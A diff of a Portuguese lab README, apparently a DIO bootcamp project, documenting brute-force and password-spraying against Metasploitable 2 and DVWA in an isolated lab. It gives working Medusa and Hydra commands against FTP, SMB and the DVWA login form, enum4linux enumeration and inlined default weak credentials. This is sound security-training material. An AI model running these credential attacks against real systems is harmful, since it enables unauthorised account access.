@@ -2,18 +2,19 @@
 
 Projeto prático de auditoria de segurança em ambiente controlado, utilizando a ferramenta **Medusa** no **Kali Linux** contra a máquina vulnerável **Metasploitable 2**. O objetivo é simular ataques de força bruta em diferentes serviços (FTP, Web e SMB) e documentar as respectivas medidas de mitigação.
 
-> ⚠️ **Aviso legal:** Todos os testes foram realizados em um laboratório isolado, montado para fins exclusivamente educacionais. Executar estas técnicas contra sistemas sem autorização é crime.
+> ⚠️ **Aviso legal:** Todos os testes foram realizados em um laboratório isolado (rede host-only), montado para fins exclusivamente educacionais. Executar estas técnicas contra sistemas sem autorização é crime.
 
 ---
 
 ## 📑 Índice
 - [Objetivos](#-objetivos)
 - [Ambiente de Laboratório](#-ambiente-de-laboratório)
-- [Reconhecimento (Nmap)](#-reconhecimento-nmap)
-- [Cenário 1 — Força Bruta em FTP](#-cenário-1--força-bruta-em-ftp)
-- [Cenário 2 — Força Bruta em Formulário Web (DVWA)](#-cenário-2--força-bruta-em-formulário-web-dvwa)
-- [Cenário 3 — Password Spraying em SMB](#-cenário-3--password-spraying-em-smb)
 - [Wordlists Utilizadas](#-wordlists-utilizadas)
+- [1. Reconhecimento (Nmap)](#1-reconhecimento-nmap)
+- [2. Força Bruta em FTP](#2-força-bruta-em-ftp)
+- [3. Password Spraying em SMB](#3-password-spraying-em-smb)
+- [4. Força Bruta em Formulário Web (DVWA)](#4-força-bruta-em-formulário-web-dvwa)
+- [5. Validação dos Acessos](#5-validação-dos-acessos)
 - [Medidas de Mitigação](#-medidas-de-mitigação)
 - [Conclusão](#-conclusão)
 - [Referências](#-referências)
@@ -36,125 +37,123 @@ Projeto prático de auditoria de segurança em ambiente controlado, utilizando a
 | Metasploitable 2 | Alvo vulnerável | Ubuntu 8.04 | `[IP_DO_ALVO]` |
 
 - **Virtualizador:** VirtualBox
-- **Configuração de rede:** Rede Interna / Host-Only (rede `labsec`), isolando o laboratório da internet.
-
-**Validação de conectividade entre as máquinas:**
-```bash
-ping -c 3 [IP_DO_ALVO]
-```
-![Teste de ping](images/ping-teste.png)
-
----
-
-## 🔎 Reconhecimento (Nmap)
-
-Antes de atacar, é preciso saber quais serviços estão expostos no alvo.
-
-```bash
-nmap -sV [IP_DO_ALVO]
-```
-
-- `-sV` → identifica os serviços e suas versões.
-
-**Resultado:** foram identificadas as portas `[ex.: 21/FTP, 80/HTTP, 139-445/SMB]` abertas.
-
-![Scan Nmap](images/nmap-scan.png)
-
----
-
-## 📁 Cenário 1 — Força Bruta em FTP
-
-Ataque de força bruta ao serviço FTP (porta 21), testando combinações de usuário e senha.
-
-```bash
-medusa -h [IP_DO_ALVO] -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp
-```
-
-- `-h` → host alvo
-- `-U` → arquivo com a lista de usuários
-- `-P` → arquivo com a lista de senhas
-- `-M ftp` → módulo do serviço FTP
-
-**Resultado:** credencial válida encontrada → `[usuario:senha]`
-
-![Medusa FTP](images/medusa-ftp.png)
-
-**Validação do acesso:**
-```bash
-ftp [IP_DO_ALVO]
-# login com a credencial descoberta
-```
-![Acesso FTP validado](images/ftp-acesso.png)
-
----
-
-## 🌐 Cenário 2 — Força Bruta em Formulário Web (DVWA)
-
-Automação de tentativas de login no **DVWA** (Damn Vulnerable Web Application), hospedado no Metasploitable em `http://[IP_DO_ALVO]/dvwa/`.
-
-> 💡 Login inicial do DVWA: `admin` / `password`. Nível de segurança configurado em **Low** para o teste.
-
-Primeiro, capture os campos do formulário (nome dos inputs e a mensagem de erro) inspecionando a página. Depois, rode o Medusa com o módulo de formulário web:
-
-```bash
-medusa -h [IP_DO_ALVO] -u admin -P wordlists/senhas.txt \
-  -M web-form \
-  -m FORM:"/dvwa/login.php" \
-  -m FORM-DATA:"post?username=admin&password=&Login=Login" \
-  -m DENY-SIGNAL:"login failed"
-```
-
-> ℹ️ Os parâmetros do formulário (`username`, `password`, mensagem de falha) variam conforme a versão. Ajuste-os ao que você viu ao inspecionar a página.
-
-**Alternativa com Hydra** (muitas vezes mais simples para formulários web):
-```bash
-hydra -l admin -P wordlists/senhas.txt [IP_DO_ALVO] \
-  http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:login failed"
-```
-
-**Resultado:** senha válida encontrada → `[senha]`
-
-![Ataque DVWA](images/dvwa-ataque.png)
-
----
-
-## 🗂️ Cenário 3 — Password Spraying em SMB
-
-Diferente da força bruta clássica (muitas senhas em um usuário), o **password spraying** testa **uma senha comum em vários usuários**, reduzindo o risco de bloqueio de conta.
-
-**1. Enumeração de usuários:**
-```bash
-enum4linux -U [IP_DO_ALVO]
-```
-![Enumeração SMB](images/smb-enum.png)
-
-**2. Password spraying com Medusa (módulo smbnt):**
-```bash
-medusa -h [IP_DO_ALVO] -U wordlists/usuarios.txt -p "msfadmin" -M smbnt
-```
-
-- `-p` (minúsculo) → testa **uma única senha** contra todos os usuários da lista.
-
-**Resultado:** usuário(s) com a senha testada → `[usuario]`
-
-![Medusa SMB](images/medusa-smb.png)
-
-**3. Validação do acesso com smbclient:**
-```bash
-smbclient -L //[IP_DO_ALVO]/ -U [usuario]
-```
-![Acesso SMB validado](images/smb-acesso.png)
+- **Rede:** Interna / Host-Only, isolando o laboratório da internet.
 
 ---
 
 ## 📝 Wordlists Utilizadas
 
-Para o laboratório foram criadas listas curtas e didáticas, incluindo credenciais fracas comuns.
+Listas curtas e didáticas, contendo credenciais fracas comuns:
 
-- [`wordlists/usuarios.txt`](wordlists/usuarios.txt)
-- [`wordlists/senhas.txt`](wordlists/senhas.txt)
+```bash
+# wordlists/users.txt
+msfadmin
+user
+postgres
+root
+service
+admin
+sys
+
+# wordlists/pass.txt
+msfadmin
+user
+postgres
+123456
+password
+service
+admin
+batman
+```
 
 > Em cenários reais, o Kali já traz wordlists robustas em `/usr/share/wordlists/` (ex.: `rockyou.txt`).
+
+---
+
+## 1. Reconhecimento (Nmap)
+
+Antes de atacar, identificamos os serviços e versões expostos no alvo.
+
+```bash
+nmap -sV [IP_DO_ALVO]
+```
+
+- `-sV` → detecta os serviços e suas versões.
+
+**Resultado:** portas abertas identificadas → `[ex.: 21/FTP, 22/SSH, 80/HTTP, 139-445/SMB]`.
+
+![Scan Nmap](images/01_nmap.png)
+
+---
+
+## 2. Força Bruta em FTP
+
+Ataque de força bruta ao serviço FTP (porta 21), testando combinações de usuário e senha.
+
+```bash
+medusa -h [IP_DO_ALVO] -U wordlists/users.txt -P wordlists/pass.txt -M ftp -t 4
+```
+
+- `-U` lista de usuários · `-P` lista de senhas · `-M ftp` módulo · `-t 4` 4 tentativas em paralelo.
+
+**Resultado:** credencial válida encontrada → `[usuario:senha]`
+
+![Medusa FTP](images/02_ftp.png)
+
+---
+
+## 3. Password Spraying em SMB
+
+Diferente da força bruta clássica, o **password spraying** testa **uma única senha** em vários usuários, reduzindo o risco de bloqueio de conta.
+
+**3.1 Enumeração de usuários:**
+```bash
+enum4linux -U [IP_DO_ALVO]
+```
+![Enumeração SMB](images/03_smb_enum.png)
+
+**3.2 Spraying com Medusa (módulo smbnt):**
+```bash
+medusa -h [IP_DO_ALVO] -U wordlists/users.txt -p "msfadmin" -M smbnt -t 4
+```
+
+- `-p` (minúsculo) → **uma senha só** contra todos os usuários da lista.
+
+**Resultado:** usuário(s) com a senha testada → `[usuario]`
+
+![Medusa SMB](images/04_smb_spray.png)
+
+---
+
+## 4. Força Bruta em Formulário Web (DVWA)
+
+Automação de tentativas de login no **DVWA**, hospedado no Metasploitable em `http://[IP_DO_ALVO]/dvwa/`.
+
+> 💡 Pré-requisitos: logar com `admin`/`password`, definir o **Security Level = Low** e capturar o cookie **PHPSESSID**.
+
+Para formulários web com cookie de sessão, utilizei o **Hydra** (mais indicado para esse cenário). Como o desafio é flexível, demonstrar a ferramenta certa para cada caso reforça o domínio técnico:
+
+```bash
+hydra -l admin -P wordlists/pass.txt [IP_DO_ALVO] \
+  http-get-form "/dvwa/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:H=Cookie: PHPSESSID=[SEU_COOKIE]; security=low:incorrect"
+```
+
+**Resultado:** senha válida encontrada → `[senha]`
+
+![Ataque DVWA](images/05_dvwa.png)
+
+---
+
+## 5. Validação dos Acessos
+
+Confirmação de que as credenciais descobertas realmente concedem acesso.
+
+```bash
+smbclient -L //[IP_DO_ALVO]/ -U [usuario]
+```
+![Validação SMB](images/06_validacao_smb.png)
+
+> 📁 As saídas completas de cada comando estão salvas na pasta [`logs/`](logs/) como evidência.
 
 ---
 
@@ -186,4 +185,5 @@ Para o laboratório foram criadas listas curtas e didáticas, incluindo credenci
 
 ---
 
-> Projeto desenvolvido como parte do desafio da **DIO (Digital Innovation One)**.
+> Projeto desenvolvido por **Edison Trajano (MisterHk)** como parte do desafio da **DIO (Digital Innovation One)**.
+🤖 Documentação estruturada com o apoio do Claude (Anthropic).
